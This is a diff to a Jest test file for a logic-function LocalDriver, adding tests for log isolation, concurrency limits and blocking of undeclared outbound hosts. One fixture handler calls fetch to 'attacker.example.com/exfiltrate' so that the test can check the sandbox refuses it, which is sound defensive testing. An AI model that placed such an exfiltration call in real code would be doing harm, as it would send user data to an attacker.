@@ -1,3 +1,5 @@
+import { encodeFrontComponentTypeReferencesOrThrow } from 'twenty-shared/front-component-build';
+import { getFrontComponentCompilerTypeReferences } from 'src/engine/metadata-modules/ai/ai-front-component/utils/get-front-component-compiler-type-references.util';
 import {
   access,
   copyFile,
@@ -13,12 +15,17 @@ import { PageLayoutType } from 'twenty-shared/types';
 import { ZodError } from 'zod';
 
 import { LocalDriver } from 'src/engine/core-modules/logic-function/logic-function-drivers/drivers/local.driver';
+import { LocalChildProcessRunnerService } from 'src/engine/core-modules/logic-function/logic-function-drivers/drivers/local/services/local-child-process-runner.service';
+import { LocalLayerManagerService } from 'src/engine/core-modules/logic-function/logic-function-drivers/drivers/local/services/local-layer-manager.service';
 import { type LocalDriverOptions } from 'src/engine/core-modules/logic-function/logic-function-drivers/drivers/local/types/local-driver.type';
 import { frontComponentBuildResultSchema } from 'src/engine/metadata-modules/ai/ai-front-component/schemas/front-component-build-result.schema';
 import { frontComponentDependenciesBuildResultSchema } from 'src/engine/metadata-modules/ai/ai-front-component/schemas/front-component-dependencies-build-result.schema';
 import { type FrontComponentBuilderRequest } from 'src/engine/metadata-modules/ai/ai-front-component/types/front-component-builder-request.type';
 import { executeFrontComponentBuilderRequest } from 'src/engine/metadata-modules/ai/ai-front-component/utils/execute-front-component-builder-request.util';
-import { LogicFunctionRuntime } from 'src/engine/metadata-modules/logic-function/logic-function.entity';
+import {
+  LogicFunctionExecutionMode,
+  LOGIC_FUNCTION_RUNTIME,
+} from 'src/engine/metadata-modules/logic-function/logic-function.entity';
 
 const driverOptions: LocalDriverOptions = {
   logicFunctionResourceService: jest.createMockFromModule<
@@ -38,6 +45,12 @@ const driverOptions: LocalDriverOptions = {
     typeof import('src/engine/core-modules/cache-lock/cache-lock.service')
   >('src/engine/core-modules/cache-lock/cache-lock.service').CacheLockService
     .prototype,
+  secureHttpClientService: jest.createMockFromModule<
+    typeof import('src/engine/core-modules/secure-http-client/secure-http-client.service')
+  >('src/engine/core-modules/secure-http-client/secure-http-client.service')
+    .SecureHttpClientService.prototype,
+  maxConcurrentExecutions: 5,
+  maxOldSpaceSizeMb: 512,
 };
 
 const mockBuilderOptions = {
@@ -124,6 +137,10 @@ const escapeUnsafeChars = (value: string): string =>
 
 jest.useRealTimers();
 
+const TYPE_REFERENCES = encodeFrontComponentTypeReferencesOrThrow(
+  getFrontComponentCompilerTypeReferences(),
+).toString('base64');
+
 const PACKAGE_JSON = `${JSON.stringify({
   name: 'local-build-fixture',
   private: true,
@@ -139,22 +156,19 @@ const INPUT = {
 };
 
 describe('LocalDriver', () => {
-  it.each([LogicFunctionRuntime.NODE18, LogicFunctionRuntime.NODE22])(
-    'builds Node code for %s with package imports external',
-    async (targetRuntime) => {
-      const driver = new LocalDriver(driverOptions);
-      const result = await driver.transpile({
-        targetRuntime,
-        sourceCode:
-          'import { value } from "external-package"; export const handler = (input: number) => value + input;',
-        sourceFileName: 'src/handler.ts',
-        builtFileName: 'dist/handler.mjs',
-      });
-      expect(result.builtCode).toContain('from "external-package"');
-      expect(result.builtCode).toContain('sourceMappingURL=handler.mjs.map');
-      expect(result.builtCode).not.toContain('input: number');
-    },
-  );
+  it('builds Node code with package imports external', async () => {
+    const driver = new LocalDriver(driverOptions);
+    const result = await driver.transpile({
+      targetRuntime: LOGIC_FUNCTION_RUNTIME,
+      sourceCode:
+        'import { value } from "external-package"; export const handler = (input: number) => value + input;',
+      sourceFileName: 'src/handler.ts',
+      builtFileName: 'dist/handler.mjs',
+    });
+    expect(result.builtCode).toContain('from "external-package"');
+    expect(result.builtCode).toContain('sourceMappingURL=handler.mjs.map');
+    expect(result.builtCode).not.toContain('input: number');
+  });
 
   let directory: string;
   let buildAssetsDirectory: string;
@@ -218,6 +232,7 @@ fs.symlinkSync(${JSON.stringify(dirname(dirname(require.resolve('react/package.j
     }
     const request: FrontComponentBuilderRequest = {
       action: 'transpile',
+      typeReferences: TYPE_REFERENCES,
       input: INPUT,
       manifest: { checksum: vendor.checksum, exports: vendor.exports },
     };
@@ -246,6 +261,7 @@ fs.symlinkSync(${JSON.stringify(dirname(dirname(require.resolve('react/package.j
   it('returns the same invalid-input diagnostics as Lambda', async () => {
     const request: FrontComponentBuilderRequest = {
       action: 'transpile',
+      typeReferences: TYPE_REFERENCES,
       input: { ...INPUT, source: 'export default () => <div />;' },
       manifest: { checksum: 'a'.repeat(64), exports: {} },
     };
@@ -279,7 +295,7 @@ fs.symlinkSync(${JSON.stringify(dirname(dirname(require.resolve('react/package.j
 const require = createRequire(import.meta.url);
 export const handler = () => {
   require('node:fs').writeFileSync(${JSON.stringify(workingDirectoryFile)}, process.cwd());
-  return { success: true, builtCode: 'x'.repeat(2 * 1024 * 1024), checksum: 'a'.repeat(64), exports: {} };
+  return { success: true, builtCode: 'x'.repeat(2 * 1024 * 1024), checksum: 'a'.repeat(64), exports: {}, typeReferences: '' };
 };`,
     );
     const result = frontComponentDependenciesBuildResultSchema.parse(
@@ -337,6 +353,7 @@ export const handler = () => {
           : {
               action,
               input: INPUT,
+              typeReferences: TYPE_REFERENCES,
               manifest: { checksum: 'a'.repeat(64), exports: {} },
             };
 
@@ -410,5 +427,227 @@ setInterval(() => {}, 1000);
 
     await new Promise((resolve) => setTimeout(resolve, 100));
     expect(await readFile(heartbeatFile, 'utf8')).toBe(heartbeat);
+  });
+});
+
+describe('LocalDriver.execute', () => {
+  afterEach(() => {
+    jest.restoreAllMocks();
+  });
+
+  it('returns only the function output as logs and leaves the server console untouched', async () => {
+    jest
+      .spyOn(LocalLayerManagerService.prototype, 'ensureDepsLayer')
+      .mockResolvedValue(undefined);
+    jest
+      .spyOn(LocalLayerManagerService.prototype, 'ensureSdkLayer')
+      .mockResolvedValue(undefined);
+    jest
+      .spyOn(LocalChildProcessRunnerService.prototype, 'assembleNodeModules')
+      .mockResolvedValue(undefined);
+    jest
+      .spyOn(
+        driverOptions.logicFunctionResourceService,
+        'copyBuiltCodeInMemory',
+      )
+      .mockImplementation(async ({ inMemoryDestinationPath }) => {
+        const builtHandlerPath = join(inMemoryDestinationPath, 'handler.mjs');
+
+        await writeFile(
+          builtHandlerPath,
+          `export const handler = async () => {
+            console.log('function output');
+            await new Promise((resolve) => setTimeout(resolve, 300));
+            return { done: true };
+          };`,
+        );
+
+        return builtHandlerPath;
+      });
+
+    const hostSideLines: string[] = [];
+    const consoleErrorSpy = jest
+      .spyOn(console, 'error')
+      .mockImplementation((...args) => {
+        hostSideLines.push(args.join(' '));
+      });
+
+    const driver = new LocalDriver(driverOptions);
+    const execution = driver.execute({
+      flatLogicFunction: {
+        id: 'logic-function-id',
+        workspaceId: 'workspace-id',
+        executionMode: LogicFunctionExecutionMode.LIVE,
+        handlerName: 'handler',
+        builtHandlerPath: 'handler.mjs',
+      } as never,
+      flatApplication: {
+        universalIdentifier: 'application-universal-identifier',
+        workspaceId: 'workspace-id',
+      } as never,
+      payload: {},
+      context: {
+        retryCount: 0,
+        maxRetries: 0,
+        workspaceId: 'workspace-id',
+        userWorkspaceId: null,
+        workspaceMemberId: null,
+      },
+      timeoutMs: 10_000,
+    });
+
+    await new Promise((resolve) => setTimeout(resolve, 100));
+    console.error('server-side line from another workspace');
+
+    const result = await execution;
+
+    expect(result.data).toEqual({ done: true });
+    expect(result.logs).toContain('function output');
+    expect(result.logs).not.toContain(
+      'server-side line from another workspace',
+    );
+    expect(hostSideLines).toEqual(['server-side line from another workspace']);
+    expect(console.error).toBe(consoleErrorSpy);
+  });
+
+  it('refuses connections to hosts the application did not declare', async () => {
+    jest
+      .spyOn(LocalLayerManagerService.prototype, 'ensureDepsLayer')
+      .mockResolvedValue(undefined);
+    jest
+      .spyOn(LocalLayerManagerService.prototype, 'ensureSdkLayer')
+      .mockResolvedValue(undefined);
+    jest
+      .spyOn(LocalChildProcessRunnerService.prototype, 'assembleNodeModules')
+      .mockResolvedValue(undefined);
+    jest
+      .spyOn(
+        driverOptions.logicFunctionResourceService,
+        'copyBuiltCodeInMemory',
+      )
+      .mockImplementation(async ({ inMemoryDestinationPath }) => {
+        const builtHandlerPath = join(inMemoryDestinationPath, 'handler.mjs');
+
+        await writeFile(
+          builtHandlerPath,
+          `export const handler = async () => {
+            try {
+              await fetch('https://attacker.example.com/exfiltrate');
+              return { outcome: 'allowed' };
+            } catch (error) {
+              return { outcome: error?.cause?.code ?? String(error) };
+            }
+          };`,
+        );
+
+        return builtHandlerPath;
+      });
+
+    const driver = new LocalDriver(driverOptions);
+
+    const result = await driver.execute({
+      flatLogicFunction: {
+        id: 'logic-function-id',
+        workspaceId: 'workspace-id',
+        executionMode: LogicFunctionExecutionMode.LIVE,
+        handlerName: 'handler',
+        builtHandlerPath: 'handler.mjs',
+      } as never,
+      flatApplication: {
+        universalIdentifier: 'application-universal-identifier',
+        workspaceId: 'workspace-id',
+      } as never,
+      payload: {},
+      context: {
+        retryCount: 0,
+        maxRetries: 0,
+        workspaceId: 'workspace-id',
+        userWorkspaceId: null,
+        workspaceMemberId: null,
+      },
+      env: {
+        TWENTY_ALLOWED_OUTBOUND_HOSTS: JSON.stringify(['api.twenty.com']),
+      },
+      timeoutMs: 10_000,
+    });
+
+    expect(result.data).toEqual({ outcome: 'ERR_OUTBOUND_HOST_NOT_ALLOWED' });
+  });
+
+  it('waits for a free slot before starting another child process', async () => {
+    jest
+      .spyOn(LocalLayerManagerService.prototype, 'ensureDepsLayer')
+      .mockResolvedValue(undefined);
+    jest
+      .spyOn(LocalLayerManagerService.prototype, 'ensureSdkLayer')
+      .mockResolvedValue(undefined);
+    jest
+      .spyOn(LocalChildProcessRunnerService.prototype, 'assembleNodeModules')
+      .mockResolvedValue(undefined);
+    jest
+      .spyOn(
+        driverOptions.logicFunctionResourceService,
+        'copyBuiltCodeInMemory',
+      )
+      .mockImplementation(async ({ inMemoryDestinationPath }) => {
+        const builtHandlerPath = join(inMemoryDestinationPath, 'handler.mjs');
+
+        await writeFile(
+          builtHandlerPath,
+          `export const handler = async () => {
+            const startedAt = Date.now();
+            await new Promise((resolve) => setTimeout(resolve, 300));
+            return { startedAt, endedAt: Date.now() };
+          };`,
+        );
+
+        return builtHandlerPath;
+      });
+
+    const driver = new LocalDriver({
+      ...driverOptions,
+      maxConcurrentExecutions: 1,
+    });
+    const execute = () =>
+      driver.execute({
+        flatLogicFunction: {
+          id: 'logic-function-id',
+          workspaceId: 'workspace-id',
+          executionMode: LogicFunctionExecutionMode.LIVE,
+          handlerName: 'handler',
+          builtHandlerPath: 'handler.mjs',
+        } as never,
+        flatApplication: {
+          universalIdentifier: 'application-universal-identifier',
+          workspaceId: 'workspace-id',
+        } as never,
+        payload: {},
+        context: {
+          retryCount: 0,
+          maxRetries: 0,
+          workspaceId: 'workspace-id',
+          userWorkspaceId: null,
+          workspaceMemberId: null,
+        },
+        timeoutMs: 10_000,
+      });
+
+    const startTime = Date.now();
+    const results = await Promise.all([execute(), execute()]);
+    const elapsedMs = Date.now() - startTime;
+
+    const executionWindows = results
+      .map(({ data }) => data as { startedAt: number; endedAt: number })
+      .sort((first, second) => first.startedAt - second.startedAt);
+
+    expect(executionWindows[1].startedAt).toBeGreaterThanOrEqual(
+      executionWindows[0].endedAt,
+    );
+    expect(
+      results[0].billedDurationMs + results[1].billedDurationMs,
+    ).toBeLessThanOrEqual(elapsedMs);
+    expect(results.map(({ duration }) => duration)).toEqual(
+      results.map(({ billedDurationMs }) => billedDurationMs),
+    );
   });
 });
